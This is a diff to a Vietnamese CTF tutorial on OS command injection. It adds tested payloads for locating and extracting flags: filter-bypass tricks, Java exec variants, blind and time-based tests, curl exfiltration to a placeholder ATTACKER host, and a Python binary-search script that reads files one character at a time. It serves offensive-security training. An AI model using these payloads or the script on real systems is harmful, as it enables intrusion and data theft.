@@ -4,7 +4,7 @@ Command injection (hay OS command injection) xảy ra khi ứng dụng **ghép d
 
 ![Nối thêm lệnh vào câu lệnh của server](hinh-anh/noi-lenh.svg)
 
-> **Môi trường đã chạy thử:** bash 5.2 và dash 0.5 trên Debian, BusyBox ash trên Alpine, PHP 8.3, Node.js 22, Python 3.12, và `cmd.exe` trên Windows 11. Mọi payload, mọi cách vượt bộ lọc trong bảng đều đã chạy trên từng shell, kết quả ghi rõ trong bảng.
+> **Môi trường đã chạy thử:** bash 5.2 và dash 0.5 trên Debian, BusyBox ash trên Alpine, PHP 8.3, Node.js 22, Python 3.12, Java 21, và `cmd.exe` trên Windows 11. Mọi payload, mọi cách vượt bộ lọc trong bảng đều đã chạy trên từng shell, kết quả ghi rõ trong bảng. Mục [Lấy flag](#lấy-flag) chạy trên một lab PHP 8.3 (Apache) giấu flag thật ở nhiều chỗ, và đã lấy ra được flag ở cả năm tình huống: thấy kết quả, chỉ thấy một dòng, bị lọc, chạy mù, không ra được Internet.
 
 ## Mục lục
 
@@ -111,10 +111,10 @@ Lệnh chạy nhưng trang không in kết quả ra. Thử theo thứ tự từ 
 **1. Ghi kết quả vào thư mục web** rồi mở bằng trình duyệt:
 
 ```bash
-;cat /flag > /var/www/html/k9x2.txt
+;cat /flag > /var/www/html/k9x2.txt #
 ```
 
-Đặt tên khó đoán và xoá tệp khi xong để người khác không nhặt được.
+Đặt tên khó đoán và xoá tệp khi xong để người khác không nhặt được. Dấu ` #` ở cuối không thừa: thiếu nó, phần đuôi `>/dev/null` của lệnh gốc có thể đè lên chuyển hướng của bạn và tạo ra một tệp rỗng, xem [Lấy flag](#bước-1-dò-xem-flag-nằm-ở-đâu).
 
 **2. Gửi dữ liệu ra ngoài** (out-of-band), nếu server ra được Internet:
 
@@ -244,7 +244,14 @@ Hai chi tiết đáng nhớ:
   bash -c {echo,BASE64_CỦA_LỆNH}|{base64,-d}|{bash,-i}
   ```
 
-  Java truyền nguyên cụm `{echo,...}|{base64,-d}|{bash,-i}` (không có dấu cách) cho `bash -c`, và bash biến dấu ngoặc nhọn thành `echo ... | base64 -d | bash -i`. Phần bash đã kiểm thử, phần Java thì chưa.
+  Java truyền nguyên cụm `{echo,...}|{base64,-d}|{bash,-i}` (không có dấu cách) cho `bash -c`, và bash biến dấu ngoặc nhọn thành `echo ... | base64 -d | bash -i`. Đã chạy thử với Java 21: lệnh `cat /flag*` mã hoá base64 in ra flag, kèm vài dòng cảnh báo vì `bash -i` không có terminal. Hai cách ngắn hơn cũng chạy:
+
+  ```text
+  sh -c cat${IFS}/flag*
+  sh -c $@|sh . echo cat /flag*
+  ```
+
+  Ở dòng đầu, Java tách được đúng ba phần `sh`, `-c`, `cat${IFS}/flag*`, rồi shell tự thay `${IFS}` bằng dấu cách và mở rộng dấu `*`. Ở dòng sau, shell ghép các phần còn lại thành `echo cat /flag*` qua `$@`, rồi chuyển cho một `sh` nữa chạy. Thiếu shell thì `Runtime.exec("cat /flag*")` báo lỗi không tìm thấy tệp tên đúng là `/flag*`.
 
 ## Máy chủ Windows
 
@@ -262,7 +269,105 @@ Với PowerShell, nối lệnh bằng `;` và thay thế lệnh bằng `$(...)`.
 
 ## Lấy flag
 
-Có RCE rồi thì đọc tiếp [Sau khi có RCE](../00-Phuong-Phap/06-Sau-Khi-Co-RCE.md): flag hay nằm ở đâu, chương trình `/readflag`, đọc tệp khi `cat` bị chặn, và reverse shell (các dòng trong đó đều đã chạy thử).
+Chạy được `id` mới chỉ là bằng chứng có lỗi. Mục này đi nốt hai bước còn lại: **dò** xem flag nằm ở đâu, rồi **đưa** nó ra theo cách trang chịu phản hồi.
+
+Mọi payload dưới đây đã chạy trên một trang PHP 8.3 (Apache, `/bin/sh` là dash, user `www-data`) giấu flag thật ở tệp `/flag.txt`, một tệp tên ngẫu nhiên, một tệp gắn từ ngoài vào container, biến môi trường `FLAG` và một tệp PHP không in gì ra trang. Trang chạy lệnh kiểu `getent hosts <dữ liệu của bạn>`, nên payload bắt đầu bằng `localhost` để lệnh gốc chạy thành công. Bài của bạn dùng `ping` hay lệnh khác thì thay bằng giá trị hợp lệ tương ứng.
+
+### Bước 1: dò xem flag nằm ở đâu
+
+Một payload trả lời luôn bốn câu hỏi: thư mục gốc có gì, biến môi trường có flag không, các tệp tên có chữ flag chứa gì, và còn tệp flag nào nằm sâu hơn:
+
+```text
+localhost;ls -la /; env | grep -i flag; head -n 50 /flag* /app/*flag* 2>/dev/null; find / -maxdepth 4 -iname '*flag*' 2>/dev/null | grep -v -e ^/proc -e ^/sys -e ^/usr #
+```
+
+Kết quả thử lộ ra đủ cả năm chỗ cất, kể cả tệp `/internal/flag.php` của một dịch vụ nội bộ mà trang web không hề nhắc tới. Ý nghĩa từng phần được giải thích ở [Tìm và lấy flag](../00-Phuong-Phap/09-Tim-Va-Lay-Flag.md#chạy-được-lệnh-shell).
+
+**Vì sao có ` #` ở cuối?** Lệnh gốc của ứng dụng thường có phần đuôi như ` 2>&1` hay `>/dev/null 2>&1`. Phần đuôi đó dính vào lệnh cuối cùng của bạn và **đè lên chuyển hướng bạn viết**: khi thử, `2>/dev/null` của payload không còn tác dụng, còn `;cat /flag* > /var/www/html/k9x2.txt` tạo ra một tệp rỗng. Dấu `#` biến phần đuôi thành chú thích. Kết thúc bằng `;` cũng được (đã thử), vì phần đuôi khi đó thành một lệnh rỗng chỉ có chuyển hướng. Gõ payload thẳng vào URL thì viết `#` thành `%23`, nếu không trình duyệt coi nó là phần fragment và không gửi phần sau đi.
+
+Không có tệp nào tên chứa chữ flag thì tìm theo nội dung (thay `FLAG{` bằng định dạng flag của giải):
+
+```text
+localhost;grep -rIl 'FLAG{' /app /srv /home /var/www /opt /tmp 2>/dev/null #
+```
+
+Trước khi chọn cách đưa flag ra ngoài, xem máy có những chương trình nào:
+
+```text
+localhost;which curl wget nc python3 perl bash busybox #
+```
+
+Image `php:8.3-apache` trả về `curl`, `perl`, `bash`. Không có `wget`, `nc`, `python3`.
+
+### Bước 2: đưa flag ra
+
+| Trang phản hồi thế nào | Payload | Ghi chú |
+|---|---|---|
+| In toàn bộ kết quả | `localhost;cat /flag*` | In mọi tệp tên bắt đầu bằng `flag` ở thư mục gốc |
+| Chỉ in dòng cuối (`exec()` của PHP) | `localhost;cat /flag* \| tr '\n' ' '` | Gộp mọi dòng thành một. Muốn xem kết quả nhiều dòng như `ls -la /` thì thêm `\| base64 -w0` rồi giải mã |
+| Chặn dấu cách, `;`, `&`, `\|`, chữ `cat`, chữ `flag` (không phân biệt hoa thường) | `localhost%0atac${IFS}/f*` | `%0a` thay cho `;`, `${IFS}` thay dấu cách, `/f*` khỏi phải viết chữ `flag`. `head${IFS}/f*` cũng chạy |
+| Như trên, cần liệt kê thư mục | `localhost%0als${IFS}-la${IFS}/` | |
+| Như trên, muốn chọn đúng một tệp | `localhost%0ac'a't${IFS}/f???_*` | `c'a't` vẫn là `cat`, `f???_*` khớp `flag_...` |
+| Như trên, dùng `<` thay dấu cách | `localhost%0atac</fl''ag.txt` | Phải ghi đủ tên tệp: dash **không** mở rộng `*` đứng sau `<`, nên `tac</f*` không in gì |
+| Chỉ báo hai trạng thái (ví dụ "máy hoạt động" và "không tìm thấy") | `localhost && [ "$(cut -c1 /flag.txt)" = F ]` | Trạng thái "hoạt động" nghĩa là đúng. Dò cả flag bằng script bên dưới |
+| Không báo gì cả | `localhost;[ "$(cut -c1 /flag.txt)" = F ] && sleep 2 #` | Đúng thì trang chậm 2 giây. Dò cả flag bằng script bên dưới |
+| Không báo gì, ghi được vào thư mục web | `localhost;cat /flag* > /var/www/html/k9x2.txt #` | Mở `/k9x2.txt` để đọc, xong việc thì xoá tệp |
+| Không báo gì, server ra được Internet | `localhost;curl -s http://ATTACKER/$(base64 -w0 /flag.txt) #` | Flag nằm trong đường dẫn của request, giải base64 là xong |
+| Như trên, muốn lấy nhiều tệp một lúc | `localhost;cat /flag* \| curl -s --data-binary @- http://ATTACKER/ #` | Gửi trong thân POST, giữ nguyên dấu xuống dòng. `curl -d` sẽ xoá chúng làm các flag dính vào nhau |
+
+Hai dòng dò đúng/sai và thời gian so sánh nguyên ký tự. Muốn dò nhanh bằng tìm kiếm nhị phân thì so sánh mã ASCII: `[ $(printf '%d' "'$(cut -c1 /flag.txt)") -gt 69 ]`. Lệnh `printf '%d' "'F"` in ra `70`, chạy được cả trên dash.
+
+### Script dò từng ký tự
+
+Script dưới đây đọc một tệp bất kỳ, mỗi ký tự khoảng 7 request. Có hai chế độ:
+
+- `dung-sai`: trang có hai trạng thái khác nhau. Kết quả thử: đọc trọn flag 28 ký tự trong tệp tên ngẫu nhiên hết 43 giây.
+- `thoi-gian`: trang giống hệt nhau, chỉ đo được thời gian. Kết quả thử: 21 ký tự hết 87 giây, vì mỗi câu trả lời "đúng" phải chờ 1 giây.
+
+```python
+import sys
+import time
+import requests
+
+URL = sys.argv[1] if len(sys.argv) > 1 else "http://target/check"
+TEP = sys.argv[2] if len(sys.argv) > 2 else "/flag.txt"
+CHE_DO = sys.argv[3] if len(sys.argv) > 3 else "dung-sai"   # hoặc "thoi-gian"
+s = requests.Session()
+
+
+def dung(dieu_kien):
+    """Hỏi server một câu đúng/sai bằng lệnh test của shell."""
+    if CHE_DO == "dung-sai":
+        r = s.get(URL, params={"ip": f"localhost && {dieu_kien}"}, timeout=10)
+        time.sleep(0.2)                                  # giữ nhịp vừa phải
+        return "May dang hoat dong" in r.text            # chữ chỉ hiện khi lệnh thành công, sửa theo bài
+    bat_dau = time.time()
+    s.get(URL, params={"ip": f"localhost;{dieu_kien} && sleep 1 #"}, timeout=10)
+    return time.time() - bat_dau > 0.9
+
+
+ket_qua = ""
+for i in range(1, 200):
+    thap, cao = 0, 127
+    while thap < cao:                                    # tìm kiếm nhị phân trên mã ASCII
+        giua = (thap + cao) // 2
+        ky_tu = f"$(head -c {i} {TEP} | tail -c 1)"
+        if dung(f"[ $(printf '%d' \"'{ky_tu}\") -gt {giua} ]"):
+            thap = giua + 1
+        else:
+            cao = giua
+    if thap == 0:                                        # gặp dấu xuống dòng hoặc hết tệp
+        break
+    ket_qua += chr(thap)
+    print(ket_qua, flush=True)
+print("Kết quả:", ket_qua)
+```
+
+Chạy: `python cmdi_do.py http://target/check /flag.txt dung-sai`. Trước khi chạy, sửa ba thứ cho đúng bài: tên tham số `ip`, giá trị hợp lệ `localhost`, và dòng chữ chỉ xuất hiện khi điều kiện đúng.
+
+Vì sao lấy ký tự bằng `head -c i | tail -c 1` mà không dùng `cut -c i`? Vì `cut` làm việc **theo từng dòng**: tệp có hai dòng thì `cut -c5` trả về hai ký tự và phép so sánh hỏng. `head -c i` lấy `i` byte đầu của cả tệp, `tail -c 1` giữ lại byte cuối cùng, tức đúng ký tự thứ `i`. Script dừng ở dấu xuống dòng đầu tiên, vừa đủ cho flag một dòng.
+
+Flag chỉ root đọc được, lệnh đọc tệp bị chặn hết, hay cần một phiên làm việc tương tác: xem [Sau khi có RCE](../00-Phuong-Phap/06-Sau-Khi-Co-RCE.md).
 
 ## Luyện tập
 
